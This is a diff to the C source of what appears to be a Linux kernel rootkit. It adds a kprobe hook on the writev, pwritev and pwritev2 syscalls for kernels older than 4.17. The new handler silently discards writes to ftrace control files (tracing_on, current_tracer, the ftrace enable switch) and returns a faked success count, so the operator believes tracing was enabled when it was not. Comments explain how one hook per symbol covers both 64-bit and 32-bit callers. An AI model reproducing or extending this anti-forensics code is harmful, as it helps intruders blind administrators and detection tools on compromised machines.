@@ -1864,6 +1864,42 @@ static notrace int nch_write_kp(struct pt_regs *regs)
     return 0;                        /* passthrough */
 }
 
+/* P6 phase 2: writev/pwritev/pwritev2 on the kprobe backend. The ftrace
+ * tier (hooked_writev_common) does exactly one thing: look the fd up,
+ * and if it is a tracing file fake a full-write success (return vlen —
+ * the IOVEC COUNT, not the byte total; the kprobe tier mirrors that
+ * observable behavior on purpose), else pass through. No content scan.
+ * The same logic here, INT3-safe: fget/fput only, no allocations, no
+ * user copies. One hook per SYMBOL covers both x64 and int-0x80
+ * callers, because a kprobe fires at the function entry where the args
+ * are already unpacked into the C ABI (fd=di, vec=si, vlen=dx) for
+ * every caller ABI — same reasoning as nch_write_kp above. pwritev's
+ * pos_lo/pos_hi and pwritev2's flags live beyond dx and are irrelevant
+ * to a drop-only hook. */
+static notrace int nch_writev_kp(struct pt_regs *regs)
+{
+    int fd = (int)regs->di;
+    unsigned long vlen = regs->dx;
+    struct file *file;
+    bool drop = false;
+
+    if (fd < 1 || vlen == 0)
+        return 0;                    /* passthrough */
+
+    file = fget(fd);
+    if (!file)
+        return 0;
+    if (is_real_ftrace_enabled(file) || is_real_tracing_on(file) ||
+        is_current_tracer(file))
+        drop = true;
+    fput(file);
+
+    if (!drop)
+        return 0;
+    regs->ax = vlen;                 /* fake full-write success */
+    return NCH_HIDE_CUSTOM;
+}
+
 #if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
 static struct ftrace_hook hooks[] = {
     HOOK("__x64_sys_write",   hooked_write,   &original_write),
@@ -1904,13 +1940,18 @@ static struct ftrace_hook hooks[] = {
     HOOK("__ia32_sys_io_uring_enter", hooked_io_uring_enter_ia32, &original_io_uring_enter2),
 };
 #else
-/* <4.17 kprobe backend (P6 phase 1): sys_write only. On 3.10/4.4 both
- * x64 and int-0x80 callers reach the SAME sys_write with args already
- * unpacked into the C ABI (rdi/rsi/rdx) — one hook covers both modes
- * (see hiding_stat.c nch_ia32_caller note). The rest of the write
- * family stays gated empty (P6): docs/KPROBE_BACKEND.md. */
+/* <4.17 kprobe backend (P6 phases 1-2): sys_write + the writev family.
+ * On 3.10/4.4 both x64 and int-0x80 callers reach the SAME syscall
+ * function with args already unpacked into the C ABI (rdi/rsi/rdx) —
+ * one hook per symbol covers both modes (see hiding_stat.c
+ * nch_ia32_caller note). Zero-copy vectors (sendfile/splice/vmsplice/
+ * tee) stay gated empty (P6 phase 3, drop-only): docs/KPROBE_BACKEND.md. */
 static struct ftrace_hook hooks[] = {
     HOOK("sys_write", nch_write_kp, NULL),
+
+    HOOK("sys_writev",   nch_writev_kp, NULL),
+    HOOK("sys_pwritev",  nch_writev_kp, NULL),
+    HOOK("sys_pwritev2", nch_writev_kp, NULL),
 };
 #endif
 
